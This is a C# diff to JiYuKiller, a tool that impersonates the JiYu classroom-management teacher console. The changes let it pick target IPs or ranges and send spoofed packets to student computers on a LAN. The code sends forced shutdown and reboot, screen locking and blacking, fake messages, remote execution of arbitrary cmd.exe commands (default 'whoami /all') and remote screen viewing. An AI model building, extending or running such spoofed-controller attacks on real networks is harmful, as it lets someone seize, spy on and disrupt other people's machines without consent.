@@ -7,6 +7,7 @@ namespace JiYuKiller.App;
 public partial class MainForm
 {
     private TextBox _teacherIpBox = null!;
+    private TextBox _jyTargetBox = null!;
     private FakeTeacherServer? _jy;
     private CancellationTokenSource? _jyAnnounceCts;
     private bool _jyOoncFlood;
@@ -21,6 +22,9 @@ public partial class MainForm
         top.Controls.Add(new Label { Text = "伪装教师IP：", AutoSize = true, Padding = new Padding(0, 5, 0, 0) });
         _teacherIpBox = new TextBox { Width = 130, PlaceholderText = "如 192.168.1.100" };
         top.Controls.Add(_teacherIpBox);
+        top.Controls.Add(new Label { Text = "目标 IP（留空=选中/已发现全部）：", AutoSize = true, Padding = new Padding(8, 5, 0, 0) });
+        _jyTargetBox = new TextBox { Width = 285, PlaceholderText = "如 192.168.110.150 或 192.168.110.150-160" };
+        top.Controls.Add(_jyTargetBox);
         var btnStart = Btn2("启动假教师端(4705/5512)");
         var btnStop = Btn2("停止");
         var btnInfo = Btn2("请求学生信息");
@@ -31,7 +35,7 @@ public partial class MainForm
         var btnPower = Btn2("关机"); var btnReboot = Btn2("重启");
         var btnLock = Btn2("锁屏"); var btnUnlock = Btn2("解锁");
         var btnBlack = Btn2("黑屏"); var btnRestoreScreen = Btn2("恢复屏幕");
-        var btnMsg = Btn2("弹消息"); var btnCmd = Btn2("执行命令");
+        var btnMsg = Btn2("广播仿真消息"); var btnCmd = Btn2("执行命令");
         var btnView = Btn2("开启屏幕监控"); var btnCloseApps = Btn2("关闭应用");
         var btnExit = Btn2("退出学生端");
         cmdBar.Controls.AddRange(new Control[] { btnPower, btnReboot, btnLock, btnUnlock, btnBlack, btnRestoreScreen, btnMsg, btnCmd, btnView, btnCloseApps, btnExit });
@@ -169,6 +173,12 @@ public partial class MainForm
 
     private void StartJiYu()
     {
+        var configured = _teacherIpBox.Text.Trim();
+        if (configured.Length > 0 && !JiYuTargetList.TryIPv4(configured, out _))
+        {
+            Log($"启动失败：伪装教师 IP「{configured}」不是有效的 IPv4 地址。");
+            return;
+        }
         StopJiYu();
         _jy = new FakeTeacherServer { TeacherIp = _teacherIpBox.Text.Trim() };
         _jy.OnLog += Log;
@@ -220,10 +230,33 @@ public partial class MainForm
 
     private List<string> SelectedJY()
     {
-        var list = _jyStudentList.SelectedItems.Cast<ListViewItem>().Select(x => x.Text).ToList();
-        if (list.Count == 0 && _jy != null) list = _jy.Students.Keys.ToList();
-        if (list.Count == 0) Log("学生列表为空：先启动假教师端等待学生上线，或选中行");
+        var spec = _jyTargetBox.Text.Trim();
+        if (spec.Length > 0 && !JiYuTargetList.IsAllAlias(spec))
+        {
+            string exclude = _jy?.ConfiguredTeacherIp ?? _teacherIpBox.Text.Trim();
+            if (!JiYuTargetList.TryParse(spec, exclude, out var explicitIps, out var err))
+            {
+                Log($"目标 IP 无效：{err}");
+                return new List<string>();
+            }
+            Log($"[目标] 指定 {explicitIps.Count} 台：{TargetPreview(explicitIps)}");
+            return explicitIps;
+        }
+        var selected = _jyStudentList.SelectedItems.Cast<ListViewItem>().Select(x => x.Text).ToList();
+        var list = selected.Count > 0 ? selected : (_jy != null ? _jy.Students.Keys.ToList() : new List<string>());
+        if (list.Count == 0) Log("目标为空：等待学生上线并选中行，或在「目标 IP」填具体地址 / 末段范围。");
+        else Log($"[目标] {(selected.Count > 0 ? "选中" : "已发现全部")} {list.Count} 台：{TargetPreview(list)}");
         return list;
+    }
+
+    private static string TargetPreview(List<string> ips)
+        => ips.Count <= 12 ? string.Join(",", ips) : string.Join(",", ips.Take(12)) + $" …（共 {ips.Count} 台）";
+
+    private int ReportSent(string label, int targets, int sent, string extra = "")
+    {
+        Log($"已向 {targets} 台发送「{label}」：{sent} 条已交给网卡，{targets - sent} 条发送失败。{extra}");
+        if (sent > 0) Log("提示：这是 UDP 单向下发，只表示报文已发出，不代表目标已执行或已收到；执行结果请在目标机核对。");
+        return sent;
     }
 
     private void BulkCmd(uint cmdId, string label)
@@ -231,8 +264,19 @@ public partial class MainForm
         if (_jy == null) { Log("请先启动假教师端"); return; }
         var ips = SelectedJY();
         if (ips.Count == 0) return;
+        if (cmdId == JiYuPacket.CmdShutdown || cmdId == JiYuPacket.CmdRestart)
+        {
+            bool reboot = cmdId == JiYuPacket.CmdRestart;
+            try
+            {
+                int sent = _jy.SendPowerBulk(ips, cmdId, 5, reboot ? "教师将重启您的计算机" : "教师将关闭您的计算机", force: true);
+                ReportSent(label, ips.Count, sent, " 使用 DMOC 电源模板，倒计时 5 秒。");
+            }
+            catch (Exception ex) { Log($"{label}发送失败：{ex.Message}"); }
+            return;
+        }
         _jy.SendCommandBulk(ips, cmdId);
-        Log($"已向 {ips.Count} 台发送「{label}」指令（cmdId=0x{cmdId:X}）");
+        Log($"已尝试向 {ips.Count} 台发送「{label}」指令（COMD cmdId=0x{cmdId:X}；目标版本兼容性未在本轮逐一验证）。");
     }
 
     private void BulkMessage()
@@ -242,10 +286,12 @@ public partial class MainForm
         if (ips.Count == 0) return;
         var text = PromptText("发送消息", "要广播的消息内容：");
         if (string.IsNullOrEmpty(text)) return;
-        // 教师 IP 未填时用假教师端的兜底值（本机局域网 IP）；旧代码直接传空串 → BuildMessage 抛 FormatException 崩 UI。
-        var pkt = JiYuPacket.BuildMessage(_jy.TeacherIp, text);
-        _jy.SendDmocBulk(ips, pkt);
-        Log($"已向 {ips.Count} 台发送消息「{text}」");
+        try
+        {
+            int sent = _jy.SendMessageBulk(ips, text);
+            ReportSent("极域仿真消息", ips.Count, sent, $" 内容「{text}」走 DMOC BuildMessage（非教师机代理的自绘窗口）。");
+        }
+        catch (Exception ex) { Log($"发送消息失败：{ex.Message}"); }
     }
 
     private void BulkRemoteRun()
@@ -253,13 +299,17 @@ public partial class MainForm
         if (_jy == null) { Log("请先启动假教师端"); return; }
         var ips = SelectedJY();
         if (ips.Count == 0) return;
-        var cmd = PromptText("执行命令", "要执行的程序路径（支持 cmd /c ...；支持 <SystemFilesDir> 等宏）：", "cmd /c echo hello");
+        var cmd = PromptText("执行命令（假教师端）", "由目标机 cmd.exe /c 执行的命令（无需自行加 cmd /c；支持 <WindowsDir> 等宏）：", "whoami /all");
         if (string.IsNullOrEmpty(cmd)) return;
         // 真实教师端 RemoteCmd.ini 里就是用宏写的命令，这里同样支持展开
         var expanded = CommandMacros.Expand(cmd);
         if (!string.Equals(expanded, cmd, StringComparison.Ordinal)) Log($"宏展开：{cmd} → {expanded}");
-        _jy.SendCommandBulk(ips, JiYuPacket.CmdRemoteRun, expanded);
-        Log($"已向 {ips.Count} 台发送执行命令「{expanded}」");
+        try
+        {
+            int sent = _jy.SendRemoteCommandBulk(ips, expanded);
+            ReportSent("远程命令", ips.Count, sent, $" 命令行：{expanded}（DMOC cmdId=0x0F，cmd.exe /c，无回显，同机约 20 秒节流）。");
+        }
+        catch (Exception ex) { Log($"执行命令发送失败：{ex.Message}"); }
     }
 
     private void BulkBlack(bool start)
@@ -297,10 +347,25 @@ public partial class MainForm
         if (_jy == null) { Log("请先启动假教师端"); return; }
         foreach (var ip in SelectedJY())
         {
-            var stream = new JiYuScreenStream(ip);
             // 同机自测（观看端与被观看端是同一块网卡）时，学生端会忽略源 IP==自身 IP 的 feature8；
             // 可用环境变量 JYK_VIEW_LOCAL_IP 指定本机另一地址（例如网卡上附加的别名 IP）作为观看端源地址。
             var localOverride = Environment.GetEnvironmentVariable("JYK_VIEW_LOCAL_IP");
+            if (JiYuScreenStream.IsLocalAddress(ip) && string.IsNullOrWhiteSpace(localOverride))
+            {
+                // 真机实测结论：目标 == 本机网卡 IP 时 StudentMain 不会推流（源 IP 与目标相同），30 秒后主动断开。
+                // v3.4.1 起本机自看自动改用本机桌面采集；观看其它机器仍走完整 UMSP（feature8 + SHCO + TKPC 重组 + H.264 解码）。
+                var localView = new RemoteViewForm($"{ip} 屏幕（本机预览）", null);
+                _jyViews[ip] = localView;
+                var cts = new CancellationTokenSource();
+                localView.Log($"检测到 {ip} 是本机 IP：StudentMain 会忽略源 IP==目标 IP 的 UMSP feature 8 观看请求。");
+                localView.Log("已自动切换为本机桌面画面（GDI 采集，约 5 帧/秒）。跨机器观看请选择其它学生的 IP，会走真实 UMSP 流（4806 + H.264 / Media Foundation）。");
+                localView.FormClosed += (s, e) => { try { cts.Cancel(); } catch { } };
+                localView.Show();
+                _ = Task.Run(() => LocalPreviewLoop(localView, cts.Token));
+                Log($"已打开 {ip} 本机屏幕预览");
+                continue;
+            }
+            var stream = new JiYuScreenStream(ip);
             if (!string.IsNullOrWhiteSpace(localOverride)) stream.LocalIp = localOverride!.Trim();
             _jyStreams.Add(stream);
             var view = new RemoteViewForm($"{ip} 屏幕（UMSP 4806）", null);
@@ -315,6 +380,31 @@ public partial class MainForm
             });
             view.Show();
             Log($"已请求 {ip} 屏幕（UMSP）");
+        }
+    }
+
+    /// <summary>本机屏幕回环预览（仅用于目标是本机 IP 的场景）。</summary>
+    internal static void LocalPreviewLoop(RemoteViewForm view, CancellationToken ct)
+    {
+        int errors = 0; long frames = 0;
+        while (!ct.IsCancellationRequested)
+        {
+            try
+            {
+                var b = SystemInformation.VirtualScreen;
+                if (b.Width <= 0 || b.Height <= 0) b = new Rectangle(0, 0, 1024, 768);
+                var bmp = new Bitmap(b.Width, b.Height, System.Drawing.Imaging.PixelFormat.Format32bppArgb);
+                using (var g = Graphics.FromImage(bmp))
+                    g.CopyFromScreen(b.Left, b.Top, 0, 0, b.Size, CopyPixelOperation.SourceCopy);
+                view.ShowBitmap(bmp);
+                if (++frames == 1) view.Log($"本机桌面采集出图：{b.Width}x{b.Height}");
+                errors = 0;
+            }
+            catch (Exception ex)
+            {
+                if (++errors <= 2) view.Log("本机画面采集失败：" + ex.Message);
+            }
+            try { ct.WaitHandle.WaitOne(200); } catch { break; }
         }
     }
 
